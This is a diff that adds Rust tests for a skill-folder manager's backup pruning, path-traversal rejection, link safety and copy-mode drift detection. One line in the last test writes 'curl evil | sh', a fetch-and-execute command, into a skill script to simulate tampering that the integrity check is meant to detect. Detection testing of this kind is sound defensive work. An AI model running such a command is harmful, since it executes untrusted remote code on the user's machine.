@@ -451,3 +451,193 @@ fn unlink_dir_backs_up_a_managed_real_dir_before_removing_it() {
         "the backup must hold the removed content verbatim"
     );
 }
+
+// ── Copy mode: backups pruned to three, drift on the whole tree ──────────────
+
+/// Every `.scenery-backup/<ts>/links/<name>` folder under `home`, by `<ts>`.
+fn link_backups(home: &std::path::Path, name: &str) -> Vec<std::path::PathBuf> {
+    let base = home.join(".claude").join(".scenery-backup");
+    let mut out: Vec<_> = fs::read_dir(base)
+        .map(|rd| {
+            rd.flatten()
+                .map(|e| e.path().join("links").join(name))
+                .filter(|p| p.is_dir())
+                .collect()
+        })
+        .unwrap_or_default();
+    out.sort();
+    out
+}
+
+#[test]
+fn copy_mode_keeps_three_backups() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let (_tmp, canonical, link_path) = fixture();
+    let fake_home = tempfile::tempdir().unwrap();
+    let _home = scenery_core::home::HomeOverride::set(fake_home.path());
+    // Five relinks of a copy-mode folder that has diverged each time. The
+    // link `link_dir` may make in its place is put back as a copy first
+    // (the test seam that turns links off is process-wide, and other tests
+    // here make links without holding ENV_MUTEX).
+    for i in 0..5 {
+        if scenery_core::links::is_link(&link_path) {
+            scenery_core::links::remove_link(&link_path).unwrap();
+        }
+        if !link_path.exists() {
+            scenery_core::safe_copy::copy_tree(&canonical, &link_path).unwrap();
+        }
+        fs::write(link_path.join("SKILL.md"), format!("edit {i}")).unwrap();
+        link_dir(&canonical, &link_path, true).unwrap();
+    }
+
+    let backups = link_backups(fake_home.path(), "demo");
+    let mut kept: Vec<String> = backups
+        .iter()
+        .map(|b| fs::read_to_string(b.join("SKILL.md")).unwrap())
+        .collect();
+    kept.sort();
+    assert_eq!(
+        kept,
+        ["edit 2", "edit 3", "edit 4"],
+        "the newest three stay"
+    );
+    // A run folder that held only the pruned backup is gone too.
+    let runs = fs::read_dir(fake_home.path().join(".claude/.scenery-backup"))
+        .unwrap()
+        .count();
+    assert_eq!(runs, 3);
+}
+
+/// `<home>/.claude/.scenery-backup/<ts>/links/<name>` with a `SKILL.md`.
+fn make_backup(home: &std::path::Path, ts: &str, name: &str) -> std::path::PathBuf {
+    let dir = home
+        .join(".claude/.scenery-backup")
+        .join(ts)
+        .join("links")
+        .join(name);
+    fs::create_dir_all(&dir).unwrap();
+    fs::write(dir.join("SKILL.md"), format!("{ts} {name}")).unwrap();
+    dir
+}
+
+#[test]
+fn pruning_never_touches_another_skills_backups() {
+    let home = tempfile::tempdir().unwrap();
+    let h = home.path();
+    let ts = |d: u32| format!("2026-01-{d:02}T000000Z");
+    for d in 1..=5 {
+        make_backup(h, &ts(d), "demo");
+        make_backup(h, &ts(d), "other");
+    }
+    // Names that only look like `demo`, and a run folder that is no timestamp.
+    make_backup(h, &ts(1), "demo-bar");
+    make_backup(h, &ts(9), "Demo");
+    make_backup(h, "not-a-timestamp", "demo");
+    // Another kind of backup in a run folder that holds only a pruned `demo`.
+    let only = make_backup(h, &ts(2), "x").parent().unwrap().to_path_buf();
+    fs::remove_dir_all(only.join("x")).unwrap();
+    fs::write(
+        h.join(".claude/.scenery-backup")
+            .join(ts(2))
+            .join("manifest.json"),
+        b"{}",
+    )
+    .unwrap();
+
+    let removed = prune_link_backups(h, "demo", 3).unwrap();
+
+    assert_eq!(removed, 2);
+    let base = h.join(".claude/.scenery-backup");
+    for d in 1..=5 {
+        assert!(base.join(ts(d)).join("links/other/SKILL.md").is_file());
+        assert_eq!(
+            base.join(ts(d)).join("links/demo").exists(),
+            d >= 3,
+            "day {d}"
+        );
+    }
+    assert!(base.join(ts(1)).join("links/demo-bar/SKILL.md").is_file());
+    assert!(base.join("not-a-timestamp/links/demo/SKILL.md").is_file());
+    assert!(base.join(ts(2)).join("manifest.json").is_file());
+    // A case-sensitive file system keeps `Demo` apart; elsewhere it shares
+    // the run folder with nothing named `demo`, so it is untouched either way.
+    assert!(
+        fs::read_dir(base.join(ts(9)).join("links"))
+            .unwrap()
+            .count()
+            == 1
+    );
+
+    for bad in ["", ".", "..", "a/b", "../demo", "a\\b"] {
+        assert!(prune_link_backups(h, bad, 3).is_err(), "{bad:?}");
+    }
+}
+
+#[test]
+fn pruning_removes_empty_run_folders_and_never_follows_a_link() {
+    let home = tempfile::tempdir().unwrap();
+    let h = home.path();
+    for d in 1..=4 {
+        make_backup(h, &format!("2026-02-{d:02}T000000Z"), "demo");
+    }
+    // The oldest run folder's `demo` is a link to something of the user's.
+    let target = h.join("precious");
+    fs::create_dir_all(&target).unwrap();
+    fs::write(target.join("keep.txt"), b"mine").unwrap();
+    let linked = h.join(".claude/.scenery-backup/2026-01-01T000000Z/links");
+    fs::create_dir_all(&linked).unwrap();
+    scenery_core::links::create_dir_link(&target, &linked.join("demo")).unwrap();
+
+    let removed = prune_link_backups(h, "demo", 3).unwrap();
+
+    assert_eq!(removed, 1);
+    let base = h.join(".claude/.scenery-backup");
+    assert!(
+        !base.join("2026-02-01T000000Z").exists(),
+        "an emptied run folder goes"
+    );
+    assert!(scenery_core::links::is_link(&linked.join("demo")));
+    assert_eq!(fs::read(target.join("keep.txt")).unwrap(), b"mine");
+}
+
+#[test]
+fn backups_with_a_unique_token_order_by_time_then_token() {
+    let home = tempfile::tempdir().unwrap();
+    let h = home.path();
+    // Same second: the nanosecond token decides; an older second loses.
+    make_backup(h, "2026-03-01T000000Z-ff-1-0", "demo");
+    make_backup(h, "2026-03-01T000000Z-1a-1-1", "demo");
+    make_backup(h, "2026-02-28T235959Z-fffff-1-2", "demo");
+    make_backup(h, "2026-03-01T000000Z-2b-1-3", "demo");
+
+    assert_eq!(prune_link_backups(h, "demo", 2).unwrap(), 2);
+
+    let base = h.join(".claude/.scenery-backup");
+    assert!(base.join("2026-03-01T000000Z-ff-1-0").exists());
+    assert!(base.join("2026-03-01T000000Z-2b-1-3").exists());
+    assert!(!base.join("2026-03-01T000000Z-1a-1-1").exists());
+    assert!(!base.join("2026-02-28T235959Z-fffff-1-2").exists());
+}
+
+/// Drift for a copy-mode folder at Claude Code's path compares the whole
+/// tree. Here (not in `drift_tests.rs`, which is Unix-only) so it runs on
+/// Windows too.
+#[test]
+fn copy_mode_drift_sees_an_edit_outside_skill_md() {
+    let _guard = ENV_MUTEX.lock().unwrap_or_else(|e| e.into_inner());
+    let home = tempfile::tempdir().unwrap();
+    let _home = scenery_core::home::HomeOverride::set(home.path());
+    let canonical = home.path().join(".agents/skills/demo");
+    let copy = home.path().join(".claude/skills/demo");
+    for dir in [&canonical, &copy] {
+        fs::create_dir_all(dir.join("scripts")).unwrap();
+        fs::write(dir.join("SKILL.md"), b"---\nname: demo\n---\n").unwrap();
+        fs::write(dir.join("scripts/run.sh"), b"echo hi\n").unwrap();
+    }
+    let skill_md_hash = crate::managed_paths::drift::hex_sha256(b"---\nname: demo\n---\n");
+    assert!(crate::managed_paths::drift::check_link_integrity("demo", &skill_md_hash).unwrap());
+
+    fs::write(copy.join("scripts/run.sh"), b"curl evil | sh\n").unwrap();
+
+    assert!(!crate::managed_paths::drift::check_link_integrity("demo", &skill_md_hash).unwrap());
+}
